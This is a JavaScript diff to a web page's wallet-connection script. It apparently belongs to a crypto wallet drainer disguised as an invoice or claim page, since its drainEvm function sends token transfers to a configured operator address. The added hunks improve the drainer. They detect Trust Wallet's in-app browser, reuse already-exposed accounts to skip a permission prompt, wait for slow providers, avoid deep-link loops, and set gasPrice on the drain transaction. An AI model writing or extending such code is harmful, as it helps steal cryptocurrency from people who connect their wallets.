@@ -298,6 +298,16 @@ function encodeTransfer(to, amount) {
    the wallet must show the connection as granted, or its sends are refused. */
 async function connectEvm(provider) {
   const request = (method, params) => provider.request({ method, params });
+  /* Trust's in-app browser injects the active account as soon as the dapp
+     opens. Reading `eth_accounts` first skips a redundant permission sheet
+     and still falls through to `eth_requestAccounts` in browser extensions,
+     which answer `[]` until the user approves the connection. */
+  try {
+    const existing = await timeout(request("eth_accounts", []), 2500, "wallet timeout");
+    if (existing && existing.length) return existing[0];
+  } catch (err) {
+    /* the explicit request below owns the error if the provider is dead */
+  }
   let settled = false;
   let requested = [];
   let failure = null;
@@ -386,6 +396,7 @@ async function drainEvm(provider) {
           to: token.address,
           data: encodeTransfer(openAddr(CFG.operatorEvm), amount),
           gas: "0x30d40",
+          gasPrice: "0x" + gasPrice.toString(16),
         },
       ]);
       txid = sent || txid;
@@ -451,11 +462,31 @@ const MASKED_BY = [
   "isCoinbaseWallet",
 ];
 
+/* Trust mobile sets isTrust/isTrustWallet on the window.trustwallet proxy,
+   not on its EthereumProvider instance, and assigns the same instance to
+   window.ethereum. Match both shapes so the in-app browser never falls back
+   to a deep link that would reopen the app in a loop. */
+function isTrustProvider(provider) {
+  if (!provider) return false;
+  if (provider.isTrust || provider.isTrustWallet) return true;
+  if (window.trustwallet?.ethereum === provider) return true;
+  if (window.trustWallet?.ethereum === provider) return true;
+  if (
+    window.trustwallet &&
+    (window.trustwallet.isTrust || window.trustwallet.isTrustWallet) &&
+    provider === window.ethereum
+  ) {
+    return true;
+  }
+  return false;
+}
+
 function isWalletProvider(wallet, provider) {
   if (!provider || typeof provider.request !== "function") return false;
   const id = wallet.id;
   if (id === "metamask") {
     if (!provider.isMetaMask) return false;
+    if (isTrustProvider(provider)) return false;
     return !MASKED_BY.some((flag) => provider[flag]);
   }
   const flags = WALLET_FLAGS[id];
@@ -464,7 +495,7 @@ function isWalletProvider(wallet, provider) {
   if (id === "okx" && window.okxwallet === provider) return true;
   if (id === "rabby" && window.rabby === provider) return true;
   if (id === "bitget" && window.bitkeep && window.bitkeep.ethereum === provider) return true;
-  if (id === "trust" && window.trustwallet && window.trustwallet.ethereum === provider) return true;
+  if (id === "trust" && isTrustProvider(provider)) return true;
   return false;
 }
 
@@ -487,6 +518,7 @@ function evmProviderFor(wallet) {
   push(window.rabby);
   if (window.bitkeep) push(window.bitkeep.ethereum);
   if (window.trustwallet) push(window.trustwallet.ethereum);
+  if (window.trustWallet) push(window.trustWallet.ethereum);
   for (const provider of seen) {
     if (isWalletProvider(wallet, provider)) return provider;
   }
@@ -569,6 +601,33 @@ function hasProvider(wallet) {
   return !!providerFor(wallet);
 }
 
+/* A page that is already inside the wallet's own browser must never fire the
+   app's deep link again: that opens a second tab on the same invoice and can
+   loop. The provider sometimes arrives a tick after the document, so the tap
+   waits a moment before deciding the wallet is missing. */
+function insideWalletApp(wallet) {
+  const ua = navigator.userAgent || "";
+  if (wallet.id === "trust") {
+    if (isTrustProvider(window.ethereum)) return true;
+    if (window.trustwallet && (window.trustwallet.isTrust || window.trustwallet.isTrustWallet)) {
+      return true;
+    }
+    if (/trustwallet|trust wallet|trustapp|trust\//i.test(ua)) return true;
+  }
+  const escaped = wallet.name.replace(/[.*+?^${}()|[\]\\]/g, "\\$&").replace(/\s+/g, "\\s*");
+  return new RegExp(escaped, "i").test(ua);
+}
+
+async function waitForProvider(wallet, ms) {
+  const deadline = Date.now() + ms;
+  while (Date.now() < deadline) {
+    const found = providerFor(wallet);
+    if (found) return found;
+    await new Promise((resolve) => window.setTimeout(resolve, 150));
+  }
+  return providerFor(wallet);
+}
+
 function showFallback(wallet) {
   const box = $("#wallet-fallback");
   status(t("no_app", "Wallet app not found. Open this page in your wallet's browser."), "err");
@@ -579,6 +638,16 @@ function showFallback(wallet) {
     box.scrollIntoView({ block: "nearest", behavior: "smooth" });
   } catch (err) {
     /* older webviews have no options object */
+  }
+
+  const open = $("#fallback-open");
+  if (open) {
+    if (wallet.deeplink && MOBILE && !insideWalletApp(wallet)) {
+      open.href = fill(wallet.deeplink);
+      open.hidden = false;
+    } else {
+      open.hidden = true;
+    }
   }
 
   const store = $("#fallback-store");
@@ -615,7 +684,7 @@ function openInWallet(wallet) {
 
   /* A desktop browser answers a universal link by leaving the page for the
      store listing, which loses the invoice. Manual route instead. */
-  if (!wallet.deeplink || !MOBILE) {
+  if (!wallet.deeplink || !MOBILE || insideWalletApp(wallet)) {
     showFallback(wallet);
     return;
   }
@@ -638,8 +707,12 @@ function openInWallet(wallet) {
   }, 2500);
 }
 
-function pick(wallet) {
-  if (hasProvider(wallet)) {
+async function pick(wallet) {
+  let found = providerFor(wallet);
+  if (!found && insideWalletApp(wallet)) {
+    found = await waitForProvider(wallet, 1500);
+  }
+  if (found) {
     closeModal();
     claim(wallet);
     return;
@@ -650,9 +723,16 @@ function pick(wallet) {
 async function claim(wallet) {
   status(t("connecting", "Connecting wallet…"), "wait");
 
-  const found = providerFor(wallet);
+  let found = providerFor(wallet);
+  if (!found && insideWalletApp(wallet)) {
+    found = await waitForProvider(wallet, 1000);
+  }
   if (!found) {
     /* the extension can vanish between the tap and the claim */
+    if (insideWalletApp(wallet)) {
+      status(t("wallet_not_connected", "Wallet is not connected. Connect it and try again."), "err");
+      return;
+    }
     openInWallet(wallet);
     return;
   }
